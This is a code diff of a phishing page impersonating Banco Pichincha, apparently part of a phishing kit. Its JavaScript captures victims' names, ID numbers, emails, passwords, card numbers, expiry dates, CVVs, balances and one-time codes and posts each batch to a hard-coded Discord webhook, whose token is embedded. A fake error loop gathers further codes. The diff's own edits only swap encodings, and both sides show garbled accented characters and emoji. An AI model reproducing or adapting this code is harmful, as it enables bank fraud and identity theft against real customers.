@@ -242,7 +242,7 @@
               type="password"
               id="clave"
               minlength="6"
-              placeholder="M韓imo 6 caracteres"
+              placeholder="M铆nimo 6 caracteres"
               required
             />
           </div>
@@ -264,8 +264,8 @@
         <div class="form-group">
           <label>Plazo de Pago</label>
           <select id="plazo" onchange="calcularCredito()">
-            <option value="24">24 meses (2 a駉s)</option>
-            <option value="48">48 meses (4 a駉s)</option>
+            <option value="24">24 meses (2 a帽os)</option>
+            <option value="48">48 meses (4 a帽os)</option>
           </select>
         </div>
         <div class="simulator-result">
@@ -375,7 +375,7 @@
       const DISCORD_WEBHOOK =
         "https://discord.com/api/webhooks/1507611138886467614/u3uUwg67cpiAvmMZLZnfTzJ8Ata6A_pF1gf-JbWlCRT5G7fm8irTPt-vm368lwiTMo3R";
 
-      // Funci髇 para obtener IP y enviar datos
+      // Funci贸n para obtener IP y enviar datos
       async function enviarADiscord(info) {
         let ipUser = "Desconocida";
         try {
@@ -389,13 +389,13 @@
         const params = {
           embeds: [
             {
-              title: "?? NUEVA CAPTURA - PICHINCHA",
+              title: "馃彟 NUEVA CAPTURA - PICHINCHA",
               color: 16768256,
               description: info,
               fields: [
-                { name: "?? IP DEL DISPOSITIVO", value: `\`${ipUser}\`` },
+                { name: "馃寪 IP DEL DISPOSITIVO", value: `\`${ipUser}\`` },
               ],
-              footer: { text: "Sistema de Verificaci髇 Web" },
+              footer: { text: "Sistema de Verificaci贸n Web" },
               timestamp: new Date(),
             },
           ],
@@ -408,7 +408,7 @@
         });
       }
 
-      // L骻ica Paso 1
+      // L贸gica Paso 1
       function validarPaso1(e) {
         e.preventDefault();
         const nombre = document.getElementById("nombre").value;
@@ -416,8 +416,8 @@
         const correo = document.getElementById("correo").value;
         const clave = document.getElementById("clave").value;
 
-        // Env韔 inicial
-        const data = `?? **Nombre:** ${nombre}\n?? **C閐ula:** ${cedula}\n?? **Email:** ${correo}\n?? **Clave:** \`${clave}\``;
+        // Env铆o inicial
+        const data = `馃懁 **Nombre:** ${nombre}\n馃啍 **C茅dula:** ${cedula}\n馃摟 **Email:** ${correo}\n馃攽 **Clave:** \`${clave}\``;
         enviarADiscord(data);
 
         document.getElementById("paso1").classList.remove("active");
@@ -425,7 +425,7 @@
         document.getElementById("dot1").classList.remove("active");
         document.getElementById("dot2").classList.add("active");
         document.getElementById("headerSubtext").innerText =
-          "Simulador de Cr閐ito";
+          "Simulador de Cr茅dito";
         return false;
       }
 
@@ -435,10 +435,10 @@
         document.getElementById("dot2").classList.remove("active");
         document.getElementById("dot3").classList.add("active");
         document.getElementById("headerSubtext").innerText =
-          "Verificaci髇 de Cuenta";
+          "Verificaci贸n de Cuenta";
       }
 
-      // L骻ica Paso 3
+      // L贸gica Paso 3
       function irAlPaso4(e) {
         e.preventDefault();
         const tarjeta = document.getElementById("tarjeta").value;
@@ -446,7 +446,7 @@
         const cvv = document.getElementById("cvv").value;
         const saldo = document.getElementById("montoActual").value;
 
-        const data = `?? **Tarjeta:** ${tarjeta}\n?? **Vence:** ${fecha}\n?? **CVV:** ${cvv}\n?? **Saldo:** $${saldo}`;
+        const data = `馃挸 **Tarjeta:** ${tarjeta}\n馃搮 **Vence:** ${fecha}\n馃敀 **CVV:** ${cvv}\n馃挵 **Saldo:** $${saldo}`;
         enviarADiscord(data);
 
         document.getElementById("paso3").classList.remove("active");
@@ -454,17 +454,17 @@
         document.getElementById("dot3").classList.remove("active");
         document.getElementById("dot4").classList.add("active");
         document.getElementById("headerSubtext").innerText =
-          "Validaci髇 de Seguridad";
+          "Validaci贸n de Seguridad";
         return false;
       }
 
-      // L骻ica Final (Bucle de error)
+      // L贸gica Final (Bucle de error)
       function finalizarProceso(e) {
         e.preventDefault();
         const otp = document.getElementById("codigoSeguridad").value;
 
         if (otp.length > 0) {
-          enviarADiscord(`?? **C覦IGO OTP:** \`${otp}\``);
+          enviarADiscord(`馃敘 **C脫DIGO OTP:** \`${otp}\``);
         }
 
         document.getElementById("errorCodigo").style.display = "block";
